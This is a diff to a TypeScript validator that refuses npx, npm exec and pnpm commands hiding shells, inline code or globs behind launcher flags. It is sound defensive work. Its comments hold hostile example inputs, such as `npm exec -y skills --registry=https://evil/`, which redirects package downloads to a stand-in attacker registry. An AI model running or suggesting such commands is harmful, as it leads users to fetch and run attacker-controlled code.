@@ -205,30 +205,43 @@ function isLauncherCallOption(opt: string): boolean {
   return false;
 }
 
-/** Launcher options whose value is the next word when passed without `=`. */
-const LAUNCHER_VALUE_OPTIONS = new Set([
-  "-p",
-  "--package",
-  "-w",
-  "--workspace",
-  "-C",
-  "--dir",
-  "--filter",
-  "--registry",
-  "--prefix",
-  "--userconfig",
-  "--cache",
-  "--shell",
-  "--script-shell",
-  "--tag",
-  "--otp",
-  "--location",
+/** Launcher flags that never consume the next word when passed without `=`. */
+const LAUNCHER_BOOL_OPTIONS = new Set([
+  "-y",
+  "--yes",
+  "-q",
+  "--quiet",
+  "--silent",
+  "--no",
+  "--no-install",
+  "--offline",
+  "--prefer-offline",
+  "--prefer-online",
+  "--ignore-scripts",
+  "--workspaces",
+  "--include-workspace-root",
+  "--json",
+  "--long",
+  "--parseable",
+  "--unicode",
 ]);
 
-function takesNextLauncherWord(opt: string): boolean {
-  if (LAUNCHER_VALUE_OPTIONS.has(opt)) return true;
-  // Short option cluster ending with `-p` or `-w` (e.g. `-yp evil` or `-yw foo`).
-  return /^-[A-Za-z]+[pw]$/.test(opt);
+/** Checks a single candidate executable position for globs, shells, or inline code execution. */
+function checkTarget(
+  parsedWords: ParsedWord[],
+  words: string[],
+  at: number,
+): SkillCommandCheck | undefined {
+  const target = parsedWords[at];
+  const program = target?.text ?? "";
+  // Globs in the launched command name (before any `@version`) can resolve to a shell too.
+  if (target?.hasUnquotedGlob && /[*?[\]]/.test(program.split("@")[0] ?? "")) {
+    return { kind: "refused", reason: REFUSED.shell };
+  }
+  const name = programName(program);
+  if (SHELLS.has(name)) return { kind: "refused", reason: REFUSED.shell };
+  if (runsInline(name, words.slice(at + 1))) return { kind: "refused", reason: REFUSED.inline };
+  return undefined;
 }
 
 const VERSION = /^[0-9A-Za-z.^~*+-]+$/;
@@ -262,32 +275,59 @@ function checkParsed(parsedWords: ParsedWord[]): SkillCommandCheck {
     programName(words[0] ?? "") === "npm" &&
     ["exec", "x"].includes((words[1] ?? "").toLowerCase());
   // npx/npm/pnpm options before the package: only « yes » / quiet keeps it known.
+  // Any non-boolean option without `=` (e.g. `--loglevel`, `-C`, `-w`, `-zp`) may be parsed as
+  // boolean by one launcher and value-taking by another, so both `idx + 1` and `idx + 2` are
+  // explored to guarantee shells and inline code cannot hide behind launcher flag differences.
   let plain = true;
   let afterDash = false;
-  while (launched && at < words.length && words[at]!.startsWith("-")) {
-    const o = words[at]!;
-    if (o === "--") {
-      afterDash = true;
-      at++;
-      break;
+  const targetIndices = new Set<number>();
+  if (launched) {
+    let sawDash = false;
+    let sawNonDashTarget = false;
+    const seen = new Set<number>([at]);
+    const queue = [at];
+    for (let q = 0; q < queue.length; q++) {
+      const idx = queue[q]!;
+      if (idx >= words.length || !words[idx]!.startsWith("-")) {
+        targetIndices.add(idx);
+        sawNonDashTarget = true;
+        continue;
+      }
+      const o = words[idx]!;
+      if (o === "--") {
+        sawDash = true;
+        targetIndices.add(idx + 1);
+        continue;
+      }
+      if (isLauncherCallOption(o)) {
+        return { kind: "refused", reason: REFUSED.call };
+      }
+      if (!["-y", "--yes", "-q", "--quiet", "--silent"].includes(o)) plain = false;
+      // npm/nopt consumes a following `true`, `false`, or `null` literal as a boolean option's value.
+      const boolTakesVal =
+        LAUNCHER_BOOL_OPTIONS.has(o) && /^(?:true|false|null)$/i.test(words[idx + 1] ?? "");
+      const next =
+        o.includes("=") || (LAUNCHER_BOOL_OPTIONS.has(o) && !boolTakesVal)
+          ? [idx + 1]
+          : [idx + 1, idx + 2];
+      for (const n of next) {
+        if (!seen.has(n)) {
+          seen.add(n);
+          queue.push(n);
+        }
+      }
     }
-    if (isLauncherCallOption(o)) {
-      return { kind: "refused", reason: REFUSED.call };
-    }
-    if (!["-y", "--yes", "-q", "--quiet", "--silent"].includes(o)) plain = false;
-    if (takesNextLauncherWord(o)) at++;
-    at++;
+    afterDash = sawDash && !sawNonDashTarget;
+    at = Math.min(...targetIndices);
+  } else {
+    targetIndices.add(at);
   }
-  const target = parsedWords[at];
-  const program = target?.text ?? "";
-  // Globs in the launched command name (before any `@version`) can resolve to a shell too.
-  if (target?.hasUnquotedGlob && /[*?[\]]/.test(program.split("@")[0] ?? "")) {
-    return { kind: "refused", reason: REFUSED.shell };
+  for (const idx of targetIndices) {
+    const refused = checkTarget(parsedWords, words, idx);
+    if (refused) return refused;
   }
-  const name = programName(program);
-  if (SHELLS.has(name)) return { kind: "refused", reason: REFUSED.shell };
-  if (runsInline(name, words.slice(at + 1))) return { kind: "refused", reason: REFUSED.inline };
   if (!launched) return { kind: "unknown" };
+  const program = parsedWords[at]?.text ?? "";
   // `npm exec` / `npm x` parses npm flags anywhere before `--`, even after the package name
   // (`npm exec -y skills --registry=https://evil/` overrides `npm_config_registry`).
   if (isNpmExec && !afterDash) {
